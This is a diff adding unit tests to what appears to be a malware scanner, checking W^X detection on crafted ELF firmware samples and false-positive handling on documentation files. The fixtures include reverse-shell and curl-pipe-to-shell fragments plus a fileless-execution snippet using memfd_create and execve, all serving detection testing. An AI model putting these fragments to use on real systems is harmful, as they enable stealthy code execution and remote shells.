@@ -270,5 +270,51 @@ class TestH4DeclarativeAndParityRefinements(unittest.TestCase):
         self.assertTrue(hearthprobe.scan_bytes("fake.ppd", fake_ppd)["detected"])
 
 
+class TestH8ToH10RealIsoResiduals(unittest.TestCase):
+    """Verify H8-H10 real-ISO residual fixes (COM32R ctors, Qcom MBN, UTF-8 archive, NEWS/README)."""
+
+    def test_com32r_ctors_abi_and_qcom_mbn_abi_with_anti_spoofing(self) -> None:
+        # Real SYSLINUX cat.c32 style: no DT_NEEDED, PT_LOAD RWX @ vaddr=0, __ctors_start + __dtors_start
+        ctors_blob = b"\x00__ctors_start\x00__ctors_end\x00__dtors_start\x00__dtors_end\x00"
+        c32 = _build_elf(
+            e_type=3, e_machine=3, is_32=True,
+            phdrs=[(1, 7, 0x0, 0x0, 0x400), (2, 6, 0x100, 0x100, 0x20)],
+            extra=ctors_blob + b"\x90" * 64,
+        )
+        self.assertNotIn("elf.rwx_segment_wx_violation", _sig_codes(hearthprobe.scan_bytes("cat.c32", c32)))
+
+        # Qualcomm MBN style: e_shnum=0, osabi=0, PT_NULL(0x07000000) + PT_NULL(0x02200000)
+        qcom_mbn = _build_elf(
+            e_type=2, e_machine=40, is_32=True,
+            phdrs=[
+                (0, 0x07000000, 0, 0, 128),
+                (0, 0x02200000, 0x100, 0x8bbd0000, 128),
+                (1, 0x8000007, 0x100, 0x8b600000, 512),
+            ],
+            extra=b"\x00" * 256,
+        )
+        self.assertNotIn("elf.rwx_segment_wx_violation", _sig_codes(hearthprobe.scan_bytes("wcnss.mbn", qcom_mbn)))
+
+        # Anti-spoofing: Qcom MBN carrying suspicious rodata crib MUST still trigger W^X!
+        qcom_spoof = _build_elf(
+            e_type=2, e_machine=40, is_32=True,
+            phdrs=[
+                (0, 0x07000000, 0, 0, 128),
+                (0, 0x02200000, 0x100, 0x8bbd0000, 128),
+                (1, 0x8000007, 0x100, 0x8b600000, 512),
+            ],
+            extra=b"memfd_create\x00" + b"\x00" * 128,
+        )
+        self.assertIn("elf.rwx_segment_wx_violation", _sig_codes(hearthprobe.scan_bytes("spoof.mbn", qcom_spoof)))
+
+    def test_project_docs_clean_and_spoof_detected(self) -> None:
+        self.assertFalse(hearthprobe.scan_bytes("NEWS.gz", gzip.compress(b"New features in tool 5.3:\nSee /dev/tcp/host/port docs and bash -i.\n"))["detected"])
+        self.assertFalse(hearthprobe.scan_bytes("README.Debian", b"Debian README for cron.\nWrites to /etc/cron.d/ in docs.\n")["detected"])
+        self.assertFalse(hearthprobe.scan_bytes("changelog.gz", gzip.compress(b"Upstream 1.2\n- fixed curl http://example.invalid | sh doc example\n"))["detected"])
+        # Anti-spoofing: fake README containing memfd_create( MUST fire
+        fake_rd = b"README\nimport ctypes\nfd = ctypes.CDLL(None).memfd_create(b'x', 0)\nos.execve(f'/proc/self/fd/{fd}', [b'x'], {})\n"
+        self.assertTrue(hearthprobe.scan_bytes("README", fake_rd)["detected"])
+
+
 if __name__ == "__main__":
     unittest.main()
